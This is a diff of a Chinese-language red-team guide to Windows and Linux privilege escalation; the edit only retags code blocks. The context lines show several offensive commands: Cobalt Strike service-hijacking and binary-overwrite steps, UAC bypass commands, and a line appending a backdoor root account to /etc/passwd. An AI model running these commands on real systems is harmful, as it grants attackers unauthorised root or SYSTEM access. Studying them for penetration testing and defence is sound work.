@@ -54,7 +54,7 @@ Invoke-AllChecks
 
 **示例**:
 
-```
+```text
 路径: C:\Program Files\Vulnerable Services\Service 1.exe
 Windows按顺序尝试:
 1. C:\Program.exe
@@ -108,7 +108,7 @@ beacon> powershell Get-ServicePermission -Name VulnService2
 
 **利用**:
 
-```
+```text
 beacon> run sc qc VulnService2                          # 查看当前配置
 beacon> mkdir C:\Temp
 beacon> upload C:\Payloads\tcp-local_x64.svc.exe
@@ -121,7 +121,7 @@ beacon> connect localhost 4444
 
 **恢复**:
 
-```
+```text
 beacon> run sc config VulnService2 binPath= "\"C:\Program Files\Vulnerable Services\Service 2.exe\""
 ```
 
@@ -140,7 +140,7 @@ beacon> powershell Get-Acl -Path "C:\Program Files\Vulnerable Services\Service 3
 
 **利用**:
 
-```
+```text
 beacon> download "Service 3.exe"                        # 备份原始文件
 beacon> run sc stop VulnService3                        # 停止服务
 beacon> upload C:\Payloads\Service 3.exe                # 覆盖二进制
@@ -268,7 +268,7 @@ sc.exe start dns
 
 **Cobalt Strike内置UAC绕过**:
 
-```
+```text
 beacon> elevate uac-token-duplication <listener>
 beacon> elevate svc-exe <listener>
 ```
@@ -355,7 +355,7 @@ schtasks /query /fo LIST /v
 
 ### 3.2 自动提权检查清单
 
-```
+```text
 □ SeImpersonatePrivilege → Potato系列
 □ SeDebugPrivilege → 父进程模拟 → SYSTEM
 □ AlwaysInstallElevated → MSI payload
@@ -634,7 +634,7 @@ echo "root2:Fdzt.eqJQ4s0g:0:0:root:/root:/bin/bash" >> /etc/passwd
 
 ### 5.1 Windows 攻击路径
 
-```
+```text
 信息收集
     ├── 用户和权限获取
     │   ├── whoami /priv (检查特权)
@@ -678,7 +678,7 @@ echo "root2:Fdzt.eqJQ4s0g:0:0:root:/root:/bin/bash" >> /etc/passwd
 
 ### 5.2 Linux 攻击路径
 
-```
+```text
 信息收集
     ├── id / sudo -l / groups
     ├── uname -a / cat /etc/issue
